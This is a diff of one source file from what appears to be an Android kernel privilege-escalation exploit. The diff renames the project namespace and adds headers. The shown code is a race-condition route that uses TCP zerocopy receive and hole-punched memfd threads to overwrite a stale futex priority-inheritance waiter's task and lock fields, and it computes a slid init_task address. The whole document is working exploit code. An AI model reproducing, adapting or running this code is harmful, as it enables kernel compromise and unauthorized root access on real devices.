@@ -3,18 +3,45 @@
 #include <sys/mman.h>
 
 #if defined(__ANDROID__)
-#include "common.h"
-#include "route/route_lifecycle.hpp"
-
-#include <linux/falloc.h>
-#include <netinet/in.h>
-#include <netinet/tcp.h>
-#include <sys/socket.h>
+#ifndef _GNU_SOURCE
+#define _GNU_SOURCE
 #endif
 
-using namespace ghostlock;
+#include "kernel/constants.hpp"
+#include "memory/payload_builder.h"
+#include "profile/accessors.hpp"
+#include "race/pi_race.h"
+#include "race/thread_ops.hpp"
+#include "route/route_lifecycle.hpp"
+#include "session/exploit_session.hpp"
+#include "session/runtime_config.h"
+#include "support/bytes.hpp"
+#include "support/logging.h"
+#include "support/native_resource.hpp"
+#include "support/time.h"
 
-namespace ghostlock::route::tcp_zerocopy {
+#include <cerrno>
+#include <cstring>
+#include <ctime>
+#include <fcntl.h>
+#include <linux/falloc.h>
+#include <linux/futex.h>
+#include <linux/memfd.h>
+#include <netinet/in.h>
+#include <netinet/tcp.h>
+#include <sched.h>
+#include <sys/prctl.h>
+#include <sys/resource.h>
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <sys/uio.h>
+#include <sys/wait.h>
+#include <unistd.h>
+#endif
+
+using namespace lsprivilege;
+
+namespace lsprivilege::route::tcp_zerocopy {
     TcpZerocopyRoute::TcpZerocopyRoute(
         race::PiRace *race_context, const memory::WriteRequest *route_request,
         const profile::TargetProfile &profile_value,
@@ -44,11 +71,13 @@ namespace ghostlock::route::tcp_zerocopy {
         punch_go.store(0);
         punch_stop.store(1);
         while (race->consumer_inflight.load()) {
-            __asm__ volatile (
-
-
-            "yield"
-            ::: "memory");
+#if defined(__aarch64__)
+            __asm__ volatile ("yield" ::: "memory");
+#elif defined(__x86_64__) || defined(__i386__)
+            __asm__ volatile ("pause" ::: "memory");
+#else
+            __asm__ volatile ("" ::: "memory");
+#endif
         }
         status.kernel_disarmed = 1;
     }
@@ -90,12 +119,12 @@ namespace ghostlock::route::tcp_zerocopy {
             status.code = ROUTE_FALLBACK_SAFE;
         }
     }
-} // namespace ghostlock::route::tcp_zerocopy
+} // namespace lsprivilege::route::tcp_zerocopy
 
 
 #if defined(__ANDROID__)
 
-namespace ghostlock::route {
+namespace lsprivilege::route {
         /* TCP zerocopy route: getsockopt(TCP_ZEROCOPY_RECEIVE) parks a frame whose
  * zc words overlap the stale waiter; zc[0x28] is waiter->task, zc[0x30]
  * waiter->lock. */
@@ -156,7 +185,7 @@ namespace ghostlock::route {
     /* Repeatedly fill and punch the context-owned zerocopy backing memfd. Input:
  * tcp_zerocopy::TcpZerocopyRoute; output: context-owned phase/error flags. */
     static void *tcp_punch_thread(void *arg) {
-        support::disable_rseq_for_thread();
+        race::disable_rseq_for_thread();
         auto *context = static_cast<tcp_zerocopy::TcpZerocopyRoute *>(arg);
         while (!context->punch_go.load() &&
                !context->punch_stop.load()) {
@@ -209,9 +238,9 @@ namespace ghostlock::route {
                 context.status.step, context.status.error_number);
         return status;
     }
-} // namespace ghostlock::route
+} // namespace lsprivilege::route
 
-namespace ghostlock::route::tcp_zerocopy {
+namespace lsprivilege::route::tcp_zerocopy {
     int32_t TcpZerocopyRoute::prepare() noexcept {
         if (!(session::g_exploit_session.heap.current.base) || !(session::g_exploit_session.heap.current.fake_lock) || !
             (session::g_exploit_session.
@@ -230,7 +259,7 @@ namespace ghostlock::route::tcp_zerocopy {
 
         page_size = (size_t) sysconf(_SC_PAGESIZE);
         punch_fd.reset(
-            (int32_t) syscall(SYS_memfd_create, "ghostlock-tcp", MFD_CLOEXEC));
+            (int32_t) syscall(SYS_memfd_create, "lsprivilege-tcp", MFD_CLOEXEC));
         if (!punch_fd.valid() ||
             fallocate(punch_fd.get(), 0, 0, (off_t) mapping_length) != 0) {
             pr_warning("tcp route memfd/fallocate errno=%d\n", errno);
@@ -263,7 +292,7 @@ namespace ghostlock::route::tcp_zerocopy {
     /* Run the route after prepare has established exclusive resource ownership. */
     route::RouteStatus TcpZerocopyRoute::execute() noexcept {
         /* waiter->task carries init_task's phys alias, not the image address */
-        uintptr_t waiter_task = ghostlock::profile::slide_init_task();
+        uintptr_t waiter_task = lsprivilege::profile::slide_init_task();
         uint32_t arm_seq = profile.tcp_arm_sequence();
         uint32_t post_hold =
                 profile.tcp_post_receive_hold_iterations();
@@ -360,6 +389,6 @@ namespace ghostlock::route::tcp_zerocopy {
         }
         return status;
     }
-} // namespace ghostlock::route::tcp_zerocopy
+} // namespace lsprivilege::route::tcp_zerocopy
 #endif // __ANDROID__
 
